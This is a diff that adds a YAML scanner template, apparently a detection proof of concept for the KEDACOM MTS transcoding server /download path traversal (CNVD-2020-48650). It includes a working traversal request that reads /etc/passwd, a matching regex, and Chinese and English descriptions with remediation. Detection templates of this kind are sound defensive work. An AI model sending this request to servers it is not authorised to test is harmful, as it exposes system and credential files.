@@ -1,0 +1,57 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv2-ys-kedacom-mts-fileread
+CVEId: "CNVD-2020-48650"
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: /download/../../../../../../etc/passwd
+    Headers: ''
+    PostData: ''
+    AdditionalParams: ''
+    Remark: '下载接口未校验路径，../ 穿越读取 /etc/passwd'
+    ExecuteCondition: ''
+MatchRules:
+  - MatchType: regex
+    ResponseIndex: -100
+    Target: body
+    Condition: regex
+    Content: "root:.*:0:0:"
+    Logic: ''
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 90
+Author: TestSecScan
+CweId: 'CWE-22'
+CvssScore: '7.5'
+Fingerprint: 'MTS转码服务器'
+Lang: [java]
+Tags: [fileread]
+TagStatus: auto
+TagSource: auto
+CvssVector: ''
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 科达 MTS 转码服务器任意文件读取（CNVD-2020-48650）
+    Description: |
+      科达（KEDACOM）MTS 转码服务器 /download 接口对文件路径未做合法性校验，攻击者可用 ../ 目录穿越读取服务器任意文件（如 /etc/passwd、配置文件中的账号口令）。
+      判定依据：读取 /etc/passwd 成功时响应体匹配 root:.*:0:0: 口令格式，非仅凭 200。
+      已知边界：仅验证类 Unix 系统的 passwd 可读场景；Windows 部署或已修补版本不命中。
+    Solution: |
+      升级官方修复版本；对 /download 接口路径做白名单校验并禁止穿越字符。
+    AffectedProducts: KEDACOM MTS 转码服务器
+  en:
+    Name: KEDACOM MTS Transcoding Server Arbitrary File Read (CNVD-2020-48650)
+    Description: |
+      The /download endpoint of KEDACOM MTS transcoding server does not validate file paths; ../ traversal reads arbitrary files such as /etc/passwd.
+      Detection: passwd content matching root:.*:0:0: in the body, not status-code-only.
+      Limits: Unix-like passwd scenario only; Windows deployments or patched versions do not match.
+    Solution: |
+      Upgrade to the vendor fix; whitelist paths on /download and reject traversal.
+    AffectedProducts: KEDACOM MTS transcoding server
